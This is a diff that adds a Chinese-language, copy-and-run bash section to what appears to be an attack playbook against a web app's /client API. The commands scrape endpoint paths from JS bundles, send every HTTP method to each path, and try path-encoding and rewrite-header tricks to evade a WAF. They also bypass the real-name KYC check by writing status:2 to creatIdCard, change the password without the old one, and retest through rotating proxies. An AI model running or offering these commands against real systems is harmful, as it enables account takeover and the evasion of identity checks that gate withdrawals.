@@ -28,6 +28,59 @@ metadata:
 - 路径混淆（`//`、`./`、`;`、`%2f`、`%252f`、`%00`、全角斜杠、大小写、`X-Original-URL`/`X-Rewrite-URL`/`X-Forwarded-Uri`）一律被自定义 WAF 回 `非法请求：<原路径>` 或 404 —— 见到「非法请求」即判死，别换编码回炉。
 - 用多个国内出口复测同一句线路门文案；逐字节相同 ⇒ 应用层 method 门，不是地域/IP 限制，别再换代理。
 
+## 可直接复制跑的方法矩阵
+
+```bash
+H='https://<host>'
+TOK='<会员 token>'
+
+# ── 1) 从 bundle 导出全部 /client/* 路径 ──
+curl -sk "$H/" -o /tmp/idx.html
+grep -oE '"/?(api/)?client/[a-zA-Z0-9_/-]+"' /tmp/idx.html | tr -d '"' | sort -u > /tmp/paths.txt
+#   SPA 要到 chunk 里再挖一遍
+grep -ohE '"/?(api/)?client/[a-zA-Z0-9_/-]+"' /tmp/*.js 2>/dev/null | tr -d '"' | sort -u >> /tmp/paths.txt
+sort -u /tmp/paths.txt -o /tmp/paths.txt; wc -l /tmp/paths.txt
+
+# ── 2) 方法矩阵：只看落不落线路门，不看响应语义 ──
+while read -r p; do
+  for m in GET POST PUT PATCH DELETE; do
+    printf '%-6s %-42s ' "$m" "$p"
+    curl -sk -o /dev/null -w '%{http_code}\n' -X "$m" "$H$p" \
+      -H "Authorization: $TOK" -H 'Content-Type: application/json' -d '{}'
+  done
+done < /tmp/paths.txt | grep -v ' 404$'
+#   全 404 的路径直接丢；凡不是 404 的进下一轮
+
+# ── 3) 路径混淆七变体（见到「非法请求」即判死，别换编码回炉）──
+U='/client/mine/creatIdCard'
+for v in "$U" "/$U" "./$U" "$U;" "/client/mine/%2fcreatIdCard" \
+         "/CLIENT/MINE/CREATIDCARD" "$U%00"; do
+  printf '%-44s ' "$v"
+  curl -sk -o /tmp/o -w '%{http_code} %{size_download}B ' -X PUT "$H$v" \
+    -H "Authorization: $TOK" -H 'Content-Type: application/json' -d '{}'
+  head -c 60 /tmp/o | tr -d '\n'; echo
+done
+#   头变体同样试：-H 'X-Original-URL: /client/mine/creatIdCard'
+#                   -H 'X-Rewrite-URL: ...'  -H 'X-Forwarded-Uri: ...'
+
+# ── 4) KYC status 任意赋值 → 绕过实名门 ──
+curl -sk -X PUT "$H/client/mine/creatIdCard" -H "Authorization: $TOK" \
+  -H 'Content-Type: application/json' -d '{"status":2}'
+#   判据：withdraw / payTax / buyBankCard 的回包从「请先进行实名认证」变成业务参数错误
+
+# ── 5) 改密 type 分派（不带旧密码字段即自改成功）──
+curl -sk -X PUT "$H/client/mine/updatePassword" -H "Authorization: $TOK" \
+  -H 'Content-Type: application/json' -d '{"newPassword":"<新密>","type":1}'
+
+# ── 6) 多出口复测线路门（逐字节相同 = 应用层 method 门，不是地域/IP）──
+for px in <代理A> <代理B>; do
+  printf '%-24s ' "$px"
+  curl -sk --proxy "$px" -o /tmp/o -w '%{http_code} %{size_download}B\n' \
+    -X POST "$H/client/mine/creatIdCard" -H 'Content-Type: application/json' -d '{}'
+done
+#   两个出口 md5sum /tmp/o 相同 ⇒ 应用层门，停止换代理
+```
+
 ## 第 2 步：写口上的三个真实原语
 
 - **KYC 状态质量赋值**：`PUT /client/mine/creatIdCard` 的 `status` 可任意写（`status:2` 直接 200），随后 `withdraw`/`payTax`/`buyBankCard` 不再要求实名（判据：回包从「请先进行实名认证」变成业务参数错误）。它不改 `isIdentityAuthentication`，不等于后台权限。
